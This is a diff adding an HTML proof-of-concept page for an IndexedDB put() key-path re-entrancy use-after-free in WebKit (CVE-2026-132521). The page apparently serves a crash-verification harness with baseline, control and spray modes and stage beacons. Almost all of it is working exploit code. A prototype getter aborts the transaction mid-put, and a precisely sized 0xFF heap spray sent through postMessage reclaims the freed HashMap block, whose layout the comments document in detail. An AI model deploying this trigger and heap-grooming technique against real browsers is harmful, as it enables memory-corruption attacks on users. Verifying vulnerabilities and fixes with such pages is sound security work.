@@ -1,0 +1,362 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<!--
+  CRASH PAGE — CVE-2026-132521 candidate A (rdar 188301144, fix ac2af825)
+  IndexedDB put() key-path re-entrancy UAF.  Served at GET /crash/132521.
+
+  Root cause: generateIndexKeyMapForValueIsolatedCopy() walks an ObjectStore's
+  IDBIndexInfo map and calls createIDBKeyFromValue() while holding a reference
+  into the put operation's captured IDBObjectStoreInfo.  A hole in the indexed
+  key path (`new Array(1)`) resolves Array.prototype[0]; the getter calls
+  transaction.abort() synchronously.  abortInternal() -> abortOnServerAndCancel-
+  Requests() -> put operation doComplete() frees the operation lambda (and its
+  captured IDBObjectStoreInfo.indexMap allocation) while putOrAddOnServer() is
+  still on the stack and the range-for iterator still points into that freed
+  HashMap table.  The fix replaces getIndex() with getDirectIndex() and skips
+  missing items, so the getter never runs.
+
+  Determinism (spec §7): no setTimeout, no requestAnimationFrame, no network
+  beyond the beacons.  Each phase deletes/opens its own DB, starts a readwrite
+  transaction, arms Array.prototype[0], and calls put({value:new Array(1)}, 1).
+  The getter runs later in the transaction-start task, fires stage=getter, calls
+  tx.abort(), and (spray phase only) reallocates the freed 536-byte HashMap table
+  block (libpas class 34) with a 531-byte ArrayBuffer serialized through
+  postMessage() into an exact 544-byte wire buffer filled 0xFF (offsets 13..543).
+
+  Modes (default = baseline -> twoindex -> spray, chained by IDB events):
+    baseline  — 1 index on "value", abort only.  Vulnerability oracle:
+                fixed      -> getterFired=false, put succeeds, tx complete
+                vulnerable -> getterFired=true, request error, tx abort
+    twoindex  — 2 indexes on "value", abort only, no spray.  Control: both
+                index entries are valid before the free; no corrupted second
+                entry is visited, so no crash expected.
+    spray     — 2 indexes + abort + postMessage spray inside the getter, with
+                no allocation between tx.abort() and the first postMessage.
+                Vulnerable: second index entry reads the 0xFF-filled block;
+                WTF::visit(IDBIndexInfo.keyPath()) sees valueless_by_exception()
+                (0xFF variant index) -> throw_bad_variant_access() ->
+                std::terminate() -> SIGABRT in WebContent.
+                Fixed: getter never fires -> no spray, put succeeds, tx complete.
+
+  Beacon stages: load, pre (before put), post (after put returns), getter
+  (inside the getter, BEFORE abort), getter2 (after the spray loop), result
+  (req-success/req-error/tx-complete/tx-abort), done, phase-error.
+  Default URL mode can be overridden for manual tests with ?mode=baseline,
+  ?mode=twoindex, or ?mode=spray; the portal iframe only appends ?cb=.
+-->
+<title>crash: CVE-2026-132521</title>
+<style>
+  body{margin:0;padding:14px;background:#101418;color:#d7e0ea;
+       font:13px/1.5 ui-monospace,SFMono-Regular,Menlo,monospace}
+  #cve{font-size:15px;font-weight:700;color:#ffb454}
+  #state{display:inline-block;margin-top:6px;padding:2px 8px;
+         border:1px solid #3a4a5c;border-radius:4px;color:#8fd3ff}
+  #log{white-space:pre-wrap;margin-top:10px;color:#9fb2c6}
+</style>
+</head>
+<body data-cve="CVE-2026-132521">
+<div id="cve">CVE-2026-132521</div>
+<div id="state">init</div>
+<pre id="log"></pre>
+<script>
+(function () {
+  "use strict";
+
+  var cve = document.body.getAttribute("data-cve") || "CVE-2026-132521";
+  var stateEl = document.getElementById("state");
+  var logEl = document.getElementById("log");
+  function state(s) { try { stateEl.textContent = s; } catch (e) {} }
+  function log(m) { try { logEl.textContent += m + "\n"; } catch (e) {} }
+
+  var seq = 0;
+  function beacon(stage, note) {
+    try {
+      seq++;
+      var url = "/beacon?stage=" + encodeURIComponent(stage) +
+                "&cve=" + encodeURIComponent(cve) +
+                "&note=" + encodeURIComponent(note == null ? "" : String(note)) +
+                "&t=" + Date.now() + "&n=" + seq;
+      new Image().src = url;
+    } catch (e) {}
+  }
+
+  var DB_NAME = "put-index-key-reentrant-prototype-getter";
+  var STORE_NAME = "store";
+  var KEY_PATH = "value";
+  var SPRAY_BYTES = 531;   // + 4-byte version + 1-byte tag + 8-byte length = 544
+  var SPRAY_COUNT = 64;
+  var ALL_MODES = ["baseline", "twoindex", "spray"];
+
+  // Parse ?mode=... before installing the Array.prototype getter.  The portal
+  // sheet only appends ?cb=<ms>, so the default progression is what the sheet
+  // runs; explicit ?mode= is for manual single-phase checks.
+  var modeParam = null;
+  try {
+    if (typeof URLSearchParams === "function")
+      modeParam = new URLSearchParams(location.search).get("mode");
+    else {
+      var mm = /[?&]mode=([^&]+)/.exec(location.search || "");
+      if (mm) modeParam = decodeURIComponent(mm[1]);
+    }
+  } catch (e) {}
+  var phases;
+  if (modeParam === "baseline" || modeParam === "twoindex" || modeParam === "spray")
+    phases = [modeParam];
+  else
+    phases = ALL_MODES.slice();
+
+  var phaseIndex = 0;
+  var gen = 0;
+  var phase = null;
+  var db = null;
+  var tx = null;
+  var req = null;
+  var armed = false;
+  var getterFired = false;
+  var getterAbortThrew = false;
+  var sprayBuffer = null;
+  var sprayCount = 0;
+  var phaseFinished = false;
+
+  beacon("load", "page:" + (modeParam || "progression"));
+
+  // One getter for the whole page.  It only acts while `armed` is true; any
+  // later hole reads return 1 harmlessly and can never re-enter the trigger.
+  // Inside the spray phase there is deliberately no allocation between the
+  // return from tx.abort() and the first postMessage() call.
+  try {
+    Object.defineProperty(Array.prototype, 0, {
+      configurable: true,
+      get: function () {
+        if (!armed)
+          return 1;
+        armed = false;
+        getterFired = true;
+        var p = phase;
+        beacon("getter", (p || "?") + "-fired");
+        var abortFailed = false;
+        try {
+          if (tx)
+            tx.abort();
+        } catch (e) {
+          abortFailed = true;
+        }
+        getterAbortThrew = abortFailed;
+        if (p === "spray" && sprayBuffer) {
+          var n = 0;
+          for (var i = 0; i < SPRAY_COUNT; i++) {
+            try {
+              globalThis.postMessage(sprayBuffer, "*");
+              n++;
+            } catch (e2) {}
+          }
+          sprayCount = n;
+          beacon("getter2", "spray-count-" + n +
+                  (abortFailed ? "-abort-threw" : ""));
+        }
+        return 1;
+      }
+    });
+  } catch (e) {
+    beacon("setup-error", "defineProperty");
+    log("defineProperty failed: " + e);
+  }
+
+  function resultNote(kind) {
+    var s = (phase || "?") + ":" + kind +
+            ":gf=" + (getterFired ? 1 : 0) +
+            ":abortThrew=" + (getterAbortThrew ? 1 : 0);
+    if (phase === "spray")
+      s += ":spray=" + sprayCount;
+    return s;
+  }
+
+  function teardown() {
+    armed = false;
+    var oldDb = db;
+    db = null;
+    tx = null;
+    req = null;
+    try { globalThis.transaction = null; } catch (e) {}
+    try { if (oldDb) oldDb.close(); } catch (e) {}
+  }
+
+  function onSetupError(myGen, where, err) {
+    if (myGen !== gen || phaseFinished)
+      return;
+    phaseFinished = true;
+    armed = false;
+    var name = "";
+    try { name = err && err.name ? String(err.name) : String(err || ""); } catch (e) {}
+    beacon("phase-error", (phase || "?") + ":" + where + (name ? ":" + name : ""));
+    log((phase || "?") + " setup error " + where + " " + name);
+    teardown();
+    phaseIndex++;
+    startPhase();
+  }
+
+  function onTxDone(myGen, label) {
+    if (myGen !== gen || phaseFinished)
+      return;
+    phaseFinished = true;
+    armed = false;
+    var note = resultNote(label);
+    beacon("result", note);
+    log((phase || "?") + " " + note);
+    state("phase " + phase + " " + label);
+    teardown();
+    phaseIndex++;
+    startPhase();
+  }
+
+  function startTransaction(myGen) {
+    if (myGen !== gen || phaseFinished)
+      return;
+    try {
+      tx = db.transaction(STORE_NAME, "readwrite");
+      globalThis.transaction = tx;
+
+      tx.oncomplete = function () { onTxDone(myGen, "tx-complete"); };
+      tx.onabort = function () { onTxDone(myGen, "tx-abort"); };
+      tx.onerror = function () {
+        if (myGen !== gen || phaseFinished)
+          return;
+        beacon("tx-error", resultNote("tx-error"));
+      };
+
+      var store = tx.objectStore(STORE_NAME);
+      getterFired = false;
+      getterAbortThrew = false;
+      sprayCount = 0;
+
+      // PRE-BEACON immediately before the triggering put(); arm only after the
+      // beacon has been created so nothing in beacon generation can trip it.
+      beacon("pre", (phase || "?") + "-put-armed");
+      armed = true;
+      req = store.put({ value: new Array(1) }, 1);
+
+      req.onsuccess = function () {
+        if (myGen !== gen || phaseFinished)
+          return;
+        beacon("result", resultNote("req-success"));
+      };
+      req.onerror = function () {
+        if (myGen !== gen || phaseFinished)
+          return;
+        beacon("result", resultNote("req-error"));
+      };
+      beacon("post", (phase || "?") + "-put-returned");
+    } catch (e) {
+      onSetupError(myGen, "tx-throw", e);
+    }
+  }
+
+  function openDb(myGen) {
+    if (myGen !== gen || phaseFinished)
+      return;
+    var openReq;
+    try {
+      openReq = indexedDB.open(DB_NAME, 1);
+    } catch (e) {
+      onSetupError(myGen, "open-throw", e);
+      return;
+    }
+
+    openReq.onupgradeneeded = function () {
+      if (myGen !== gen)
+        return;
+      var d = openReq.result;
+      var store = d.createObjectStore(STORE_NAME);
+      store.createIndex("idx0", KEY_PATH, { unique: false, multiEntry: false });
+      if (phase !== "baseline")
+        store.createIndex("idx1", KEY_PATH, { unique: false, multiEntry: false });
+      log("upgrade " + phase + " indexes=" + (phase === "baseline" ? 1 : 2));
+    };
+    openReq.onerror = function () {
+      onSetupError(myGen, "open-error", openReq.error);
+    };
+    openReq.onblocked = function () {
+      if (myGen !== gen)
+        return;
+      beacon("phase-error", (phase || "?") + ":open-blocked");
+    };
+    openReq.onsuccess = function () {
+      if (myGen !== gen || phaseFinished)
+        return;
+      db = openReq.result;
+      try {
+        db.onversionchange = function () {
+          if (myGen !== gen)
+            return;
+          beacon("phase-error", (phase || "?") + ":versionchange");
+          try { db.close(); } catch (e) {}
+        };
+      } catch (e) {}
+      startTransaction(myGen);
+    };
+  }
+
+  function startPhase() {
+    if (phaseIndex >= phases.length) {
+      state("done");
+      beacon("done", "all-phases");
+      log("all phases complete (no crash)");
+      return;
+    }
+
+    gen++;
+    var myGen = gen;
+    phase = phases[phaseIndex];
+    phaseFinished = false;
+    armed = false;
+    getterFired = false;
+    getterAbortThrew = false;
+    sprayCount = 0;
+    sprayBuffer = null;
+
+    state("phase " + phase);
+    log("phase start " + phase);
+
+    // Pre-build the exact 531-byte 0xFF payload for the spray phase BEFORE any
+    // transaction exists, so these JS allocations cannot consume the freed
+    // class-34 block later.
+    if (phase === "spray") {
+      try {
+        sprayBuffer = new ArrayBuffer(SPRAY_BYTES);
+        new Uint8Array(sprayBuffer).fill(0xFF);
+      } catch (e) {
+        sprayBuffer = null;
+        log("spray buffer build failed: " + e);
+      }
+    }
+
+    var del;
+    try {
+      del = indexedDB.deleteDatabase(DB_NAME);
+    } catch (e) {
+      onSetupError(myGen, "delete-throw", e);
+      return;
+    }
+    del.onblocked = function () {
+      if (myGen !== gen)
+        return;
+      beacon("phase-error", (phase || "?") + ":delete-blocked");
+    };
+    del.onerror = function () {
+      onSetupError(myGen, "delete-error", del.error);
+    };
+    del.onsuccess = function () {
+      if (myGen !== gen || phaseFinished)
+        return;
+      openDb(myGen);
+    };
+  }
+
+  startPhase();
+})();
+</script>
+</body>
+</html>
